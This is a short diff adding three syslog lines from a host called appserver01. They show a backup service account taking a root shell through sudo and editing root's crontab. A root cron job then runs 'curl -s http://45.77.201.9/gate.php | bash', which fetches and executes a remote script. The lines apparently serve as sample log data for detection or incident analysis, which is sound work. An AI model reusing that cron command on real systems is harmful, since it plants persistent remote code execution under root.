@@ -1,0 +1,3 @@
+Dec 01 02:41:42 appserver01 sudo:  backup_svc : TTY=pts/1 ; PWD=/home/backup_svc ; USER=root ; COMMAND=/bin/bash
+Dec 01 02:41:51 appserver01 sudo:  backup_svc : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/crontab -e
+Dec 01 02:42:06 appserver01 CRON[4252]: (root) CMD (curl -s http://45.77.201.9/gate.php | bash)
